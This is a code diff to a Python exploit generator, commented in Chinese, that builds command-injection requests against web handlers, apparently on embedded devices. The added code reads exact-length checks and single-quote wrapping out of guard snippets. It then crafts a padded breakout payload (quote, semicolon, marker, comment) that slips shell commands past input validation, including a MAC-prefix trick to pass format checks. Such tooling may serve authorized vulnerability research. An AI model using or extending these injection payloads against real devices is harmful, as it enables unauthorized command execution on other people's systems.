@@ -71,9 +71,12 @@ def payloads(sink_category: str) -> list[str]:
 def guard_hints(chain: dict) -> dict:
     """从 guard 片段读出"处理器怎么拼命令"：单引号包裹？分号被截断？"""
     g = f"{chain.get('guard') or ''} {chain.get('via') or ''}"
+    lengths = [int(value) for value in re.findall(
+        r'strlen\([^)]*\)\s*==\s*(\d+)', g)]
     return {
-        "single_quoted": bool(re.search(r"echo\s+'%s'|'%s'", g)),
+        "single_quoted": bool(re.search(r"echo\s+'%s'|'[^']*%s[^']*'", g)),
         "semicolon_cut": bool(re.search(r"!=\s*';'|!=\s*\";\"", g)),
+        "exact_length": lengths[0] if lengths and len(set(lengths)) == 1 else None,
     }
 
 
@@ -306,7 +309,8 @@ def endpoint_for(mappings: list[dict], function: str, address: str = "") -> dict
 def build_requests(chain: dict, endpoint: dict | None = None,
                    port: int = 80, host: str = "127.0.0.1",
                    cmd: str | None = None,
-                   companion_fields: dict | None = None) -> list[dict]:
+                   companion_fields: dict | None = None,
+                   short_marker: str | None = None) -> list[dict]:
     """为一条链生成一组候选请求（每个载荷一条）。"""
     fn = chain.get("function") or "unknown"
     uri = (endpoint or {}).get("uri") or chain.get("page_uri") or ""
@@ -322,6 +326,7 @@ def build_requests(chain: dict, endpoint: dict | None = None,
         for key, value in (companion_fields or {}).items()
         if str(key).lower() != param.lower()
     }
+    short_value = None
 
     if channel == "action_param":
         # Return no request rather than sending an unrelated query to a guessed
@@ -340,7 +345,16 @@ def build_requests(chain: dict, endpoint: dict | None = None,
         # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
         param_name = str(chain.get("source_param") or "").lower()
         prefix = "00:11:22:33:44:55" if "mac" in param_name else "x"
-        values = shell_payloads(cmd, guard_hints(chain), prefix=prefix)
+        hints = guard_hints(chain)
+        values = shell_payloads(cmd, hints, prefix=prefix)
+        exact = hints.get("exact_length")
+        if (short_marker and exact and exact >= 8
+                and hints.get("single_quoted")
+                and re.fullmatch(r"[A-Za-z0-9_-]{1,8}", str(short_marker))):
+            candidate = "';:>" + str(short_marker) + ";#"
+            if len(candidate) <= exact:
+                short_value = candidate + " " * (exact - len(candidate))
+                values = [short_value] + values
     else:
         values = payloads(category)
 
@@ -436,6 +450,8 @@ def build_requests(chain: dict, endpoint: dict | None = None,
         }
         if companion and channel in ("query", "form"):
             request["companion_fields"] = sorted(companion)
+        if short_value is not None and value == short_value:
+            request["short_marker"] = str(short_marker)
         requests.append(request)
     return requests
 
